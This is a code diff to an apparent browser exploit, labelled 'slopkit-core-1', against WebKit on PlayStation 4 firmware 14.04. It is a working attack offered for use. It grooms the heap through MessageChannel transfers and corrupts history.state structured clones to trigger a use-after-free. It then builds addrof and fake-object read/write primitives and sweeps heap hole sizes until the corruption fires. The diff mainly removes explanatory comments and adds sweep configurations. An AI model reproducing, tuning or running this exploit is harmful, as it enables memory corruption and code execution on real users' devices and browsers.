@@ -108,13 +108,11 @@ const CARRIER_CAP = HX_MEM ? HX_MEM.slots : 12000000;
 let CARRIER_SLOTS = Math.min(CARRIER_CAP, (function(){try{var gs=new URLSearchParams(location.search).getAll("g");for(var i=0;i<gs.length;i++){var kv=gs[i].split(":");if(kv[0]==="slots"){var n=parseInt(kv[1],10);if(n>0)return n;}}return 400000;}catch(e){return 400000;}})());
 let CARRIER_BYTES = CARRIER_SLOTS * 8;
 
-const CARRIER_MAX = 8700000; 
+const CARRIER_MAX = 8700000;
 
 function growCarrier(minSlots) {
   const cap = Math.min(CARRIER_CAP, CARRIER_MAX);
   if (CARRIER_SLOTS >= cap) return false;
-  
-  
   if (minSlots > cap) return false;
   CARRIER_SLOTS = Math.min(cap, Math.max(minSlots, CARRIER_SLOTS * 4));
   CARRIER_BYTES = CARRIER_SLOTS * 8;
@@ -154,35 +152,35 @@ const FINAL_HOLE_SIZE = _g("final", HX_MEM ? HX_MEM.final : 0x80000);
 
 const SWEEP_MODE = _g("sweep", 0) === 1;
 
-// 25 hole-size configs — sweep bfly, early, final, pred independently.
-// Activated per-attempt when g=sweep:1 is in the URL.
-// Goal: find the config where arrlen !== 65536 (SSV confusion fires on 14.04).
 const SWEEP_HOLE_CONFIGS = [
-  { bfly: 0x060000, early: 0x060000, final: 0x080010 }, // 0: baseline (run50)
-  { bfly: 0x040000, early: 0x060000, final: 0x080010 }, // 1
-  { bfly: 0x020000, early: 0x060000, final: 0x080010 }, // 2
-  { bfly: 0x080000, early: 0x060000, final: 0x080010 }, // 3
-  { bfly: 0x100000, early: 0x060000, final: 0x080010 }, // 4
-  { bfly: 0x200000, early: 0x060000, final: 0x080010 }, // 5
-  { bfly: 0x300000, early: 0x060000, final: 0x080010 }, // 6
-  { bfly: 0x400000, early: 0x060000, final: 0x080010 }, // 7
-  { bfly: 0x060000, early: 0x040000, final: 0x080010 }, // 8
-  { bfly: 0x060000, early: 0x100000, final: 0x080010 }, // 9
-  { bfly: 0x060000, early: 0x200000, final: 0x080010 }, // 10
-  { bfly: 0x060000, early: 0x060000, final: 0x040000 }, // 11
-  { bfly: 0x060000, early: 0x060000, final: 0x100000 }, // 12
-  { bfly: 0x060000, early: 0x060000, final: 0x200000 }, // 13
-  { bfly: 0x060000, early: 0x060000, final: 0x400000 }, // 14
-  { bfly: 0x080000, early: 0x080000, final: 0x100000 }, // 15
-  { bfly: 0x100000, early: 0x100000, final: 0x100000 }, // 16
-  { bfly: 0x200000, early: 0x100000, final: 0x200000 }, // 17
-  { bfly: 0x040000, early: 0x040000, final: 0x040000 }, // 18
-  { bfly: 0x020000, early: 0x020000, final: 0x020000 }, // 19
-  { bfly: 0x010000, early: 0x010000, final: 0x020000 }, // 20
-  { bfly: 0x500000, early: 0x200000, final: 0x400000 }, // 21
-  { bfly: 0x800000, early: 0x400000, final: 0x800000 }, // 22
-  { bfly: 0x060000, early: 0x060000, final: 0x080010, pred: 0x100000 }, // 23
-  { bfly: 0x060000, early: 0x060000, final: 0x080010, pred: 0x200000 }, // 24
+  { bfly: 0x060000, early: 0x060000, final: 0x080010 },
+  { bfly: 0x040000, early: 0x060000, final: 0x080010 },
+  { bfly: 0x020000, early: 0x060000, final: 0x080010 },
+  { bfly: 0x080000, early: 0x060000, final: 0x080010 },
+  { bfly: 0x100000, early: 0x060000, final: 0x080010 },
+  { bfly: 0x200000, early: 0x060000, final: 0x080010 },
+  { bfly: 0x300000, early: 0x060000, final: 0x080010 },
+  { bfly: 0x400000, early: 0x060000, final: 0x080010 },
+  { bfly: 0x060000, early: 0x040000, final: 0x080010 },
+  { bfly: 0x060000, early: 0x100000, final: 0x080010 },
+  { bfly: 0x060000, early: 0x200000, final: 0x080010 },
+  { bfly: 0x060000, early: 0x060000, final: 0x040000 },
+  { bfly: 0x060000, early: 0x060000, final: 0x100000 },
+  { bfly: 0x060000, early: 0x060000, final: 0x200000 },
+  { bfly: 0x060000, early: 0x060000, final: 0x400000 },
+  { bfly: 0x080000, early: 0x080000, final: 0x100000 },
+  { bfly: 0x100000, early: 0x100000, final: 0x100000 },
+  { bfly: 0x200000, early: 0x100000, final: 0x200000 },
+  { bfly: 0x040000, early: 0x040000, final: 0x040000 },
+  { bfly: 0x020000, early: 0x020000, final: 0x020000 },
+  { bfly: 0x010000, early: 0x010000, final: 0x020000 },
+  { bfly: 0x500000, early: 0x200000, final: 0x400000 },
+  { bfly: 0x800000, early: 0x400000, final: 0x800000 },
+  { bfly: 0x060000, early: 0x060000, final: 0x080010, pred: 0x100000 },
+  { bfly: 0x060000, early: 0x060000, final: 0x080010, pred: 0x200000 },
+  { bfly: 0x0c0000, early: 0x0c0000, final: 0x0c0000, pred: 0x0c0000 },
+  { bfly: 0x180000, early: 0x080000, final: 0x180000, pred: 0x180000 },
+  { bfly: 0x030000, early: 0x030000, final: 0x060000, pred: 0x040000 },
 ];
 
 let sweepConfigIndex = 0;
@@ -198,7 +196,6 @@ const COMPOSE_DELAY_MS = _g("comp", 100);
 
 const CORE_MEM_WITHOUT_CARRIER =
   DRAIN_COUNT * DRAIN_SIZE +
-  // SLAB_SIZE removed: run42 uses String holes (can't transfer via MessageChannel, freed via GC)
   BUTTERFLY_HOLE_SIZE * 2 +
   SEPARATOR_SIZE * 2 +
   EARLY_HOLE_SIZE +
@@ -211,9 +208,6 @@ globalThis.__CORE_MEM_INFO =
     hx1400: HX1400_LIGHT_CORE,
     memLevel: HX_MEM_LEVEL,
     profile: HX_MEM ? HX_MEM.name : null,
-
-    
-    
     get slots() {
       return CARRIER_SLOTS;
     },
@@ -222,10 +216,8 @@ globalThis.__CORE_MEM_INFO =
     },
     slotsStart: CARRIER_SLOTS,
     slotsCap: CARRIER_CAP,
-
     drainCount: DRAIN_COUNT,
     drainSize: DRAIN_SIZE,
-
     slabSize: SLAB_SIZE,
     get estimatedBytes() {
       return CORE_MEM_WITHOUT_CARRIER + CARRIER_BYTES;
@@ -233,15 +225,12 @@ globalThis.__CORE_MEM_INFO =
   });
 
 const RW_BUFFER_SIZE = 0x100;
-
 const IDENT_OFFSET = 0x20;
-
 const LEAK_SLOT_INDEX = 2;
 const LEAK_SLOT_OFFSET = 0x10 + 8 * LEAK_SLOT_INDEX;
 
 const REVISION = "slopkit-core-1";
 const attemptKey = `${REVISION}:attempts`;
-
 const burstKey = `${REVISION}:burst`;
 
 const rwHeader = new Uint8Array(CELL_BYTES);
@@ -354,7 +343,6 @@ const profile = {
   nativeExecType: UNSEEN,
   nativeExecFlags: UNSEEN,
   cellSize: UNSEEN,
-
   vectorOffset: 0x10,
   inlineSlotOffset: 0x10,
   butterflyOffset: 0x08,
@@ -851,7 +839,6 @@ function buildAndStoreGraph() {
   emit("SSV-BUILD", `k=${K}-n=${DRAIN_COUNT}`);
   fillerGraph = new Array(0xfffd);
   let pos = 0;
-  // BigInt removed: PS4 14.04 structured clone throws on deserialize. Plain object has same heap footprint.
   for (let b = 0; b < FILLER_BIGINTS; ++b)
     fillerGraph[pos++] = { __f: b };
   for (let o = 0; o < FILLER_OBJECTS; ++o) fillerGraph[pos++] = {};
@@ -875,8 +862,6 @@ function prepareAddrof() {
   };
 
   emit("ADDROF-PREP-BEGIN", `slots=${CARRIER_SLOTS}-bytes=${CARRIER_BYTES}`);
-  
-  
   for (let i = 0; i < CARRIER_SLOTS; i++) getterCarrier[i] = 0;
   buildFakeHost();
   for (let i = 0; i < 8; ++i) rwView[IDENT_OFFSET + i] = identityMagic[i];
@@ -899,10 +884,7 @@ function runAddrofCapture() {
     copiedLength = capturedString.length;
     for (let i = 0; i < 16; i++)
       capturedWords[i] = capturedString.charCodeAt(7 + i);
-
-    
     capturedString = null;
-
     captureState = 1;
   } catch (error) {
     captureError = error;
@@ -956,8 +938,6 @@ function loadHistoryCritical() {
     result = history.state;
     compositionLength = result.length;
 
-    // Accept any length that's clearly corrupted (>uncorrupted 0x10000).
-    // EXPECTED_LENGTH=0x50001 is 13.52-specific; 14.04 heap gives a different ptr prefix.
     emit(
       "LENGTH-CHECK",
       `actual=${compositionLength}` +
@@ -965,20 +945,15 @@ function loadHistoryCritical() {
         `-uncorrupted=65536` +
         `-diverged=${compositionLength !== 65536}`,
     );
-    // run33: length gate bypassed — expose clone-miss vs downstream sub-reasons.
-    // 65536 == uncorrupted outerGraph length; UAF fires when length >> 0x10000.
 
     if (result[1] === result[DUPLICATE_INDEX]) {
       const fakeHigh = Math.floor(fakeAddress / 0x100000000);
       const fakeLow32 = fakeAddress - fakeHigh * 0x100000000;
-      const ctrl = result[CONTROL_INDEX]; // -64000 means butterfly covers idx 65535
+      const ctrl = result[CONTROL_INDEX];
       result[DUPLICATE_INDEX] = undefined;
       candidate = null;
       result = null;
       clearPredecessor();
-      // Embed fake-low32 and ctrl in compositionSubReason so they appear in
-      // the AUTO-RETRY-SCHEDULED line (display filter hides GROOM-EXPECT emit).
-      // fake-low32 = what arrlen should be if groom fires; ctrl=-64000 = large bfly.
       compositionSubReason = "fake=" + fakeLow32 + "/ctrl=" + ctrl + "/gc=" + (typeof window.gc === "function") + (SWEEP_MODE ? "/sw=" + sweepConfigIndex : "");
       retrySafe = true;
       compositionState = 2;
@@ -1287,9 +1262,6 @@ function runGroomAndLoad() {
       `idx=${sweepConfigIndex}-bfly=${hex(bflySz)}-early=${hex(earlySz)}-final=${hex(finalSz)}-pred=${hex(predSz)}`);
 
     const channel = new MessageChannel();
-    // run50: close port2 (receiver) only — port1 must stay open so postMessage
-    // actually processes transferables. If port1 is closed, WebKit returns early
-    // before detaching buffers and backing stores are never freed.
     channel.port2.close();
 
     for (let i = 0; i < DRAIN_COUNT; ++i)
@@ -1402,10 +1374,8 @@ function beginComposition() {
   const fakeChars = copiedLength >= 8 ? copiedLength - 8 : 0;
   const sourceCovered = fakeChars * 2 <= CARRIER_BYTES;
 
-  
   const requiredSourceBytes = fakeChars * 2;
-  const minimumSlots =
-    Math.ceil(requiredSourceBytes / 8);
+  const minimumSlots = Math.ceil(requiredSourceBytes / 8);
 
   emit(
     "ADDROF-COVERAGE",
@@ -1435,7 +1405,6 @@ function beginComposition() {
     return;
   }
 
-  
   capturedString = null;
   capturedWords = null;
   preparedSymbolObject = null;
